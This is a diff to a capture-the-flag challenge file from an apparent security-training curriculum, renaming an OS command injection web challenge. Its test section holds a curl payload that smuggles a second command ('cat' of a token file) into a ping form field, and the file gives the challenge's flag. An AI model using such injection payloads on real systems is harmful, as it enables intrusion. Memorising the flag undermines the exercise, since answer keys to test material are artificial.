@@ -1,4 +1,4 @@
-title: CloudPing Diagnostics - Command Injection
+title: Trailline - Command Injection
 category: web
 difficulty: intermediate
 estimated_time: 40
@@ -19,7 +19,7 @@ learning_concepts:
   - "web application security"
   - "HTTP request and response"
   - "attack surface mapping"
-  - "cloudping diagnostics - command injection"
+  - "trailline diagnostics - command injection"
   - "web application feature that interacts with the"
 competency_tags:
   - "web.command_injection"
@@ -50,7 +50,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "CloudPing's network diagnostic tool passes user input directly to a system command. Exploit OS command injection to execute arbitrary commands and extract assessment tokens."
+description: "Trailline's network diagnostic tool passes user input directly to a system command. Exploit OS command injection to execute arbitrary commands and extract assessment tokens."
 
 randomize_ip_offsets: true
 visibility: course
@@ -58,7 +58,7 @@ week: 6
 flag: "OCR{cmd_1nj3ct3d}"
 
 scenario: |
-  CloudPing Diagnostics offers a web-based network diagnostic tool that
+  Trailline offers a web-based network diagnostic tool that
   customers use to test connectivity to their cloud infrastructure. The tool
   accepts a hostname or IP address and runs a ping test, displaying the
   results in the browser.
@@ -102,7 +102,7 @@ workbook: "wiki/range/webpt/CH_WEB02B_API_And_Injection/02_Command_Injection/"
 topology:
   nodes:
     - id: "webapp"
-      label: "CloudPing Server"
+      label: "Trailline Server"
       type: "server"
       ip_offset: "18"
       ports: [80]
@@ -130,7 +130,7 @@ test:
       expect: "1"
 
     - name: "Extract token 1 via command injection"
-      command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /opt/cloudping/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1"
+      command: "curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /opt/trailline/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1"
       expect: "cmd"
 
     - name: "Extract token 2 via command injection"
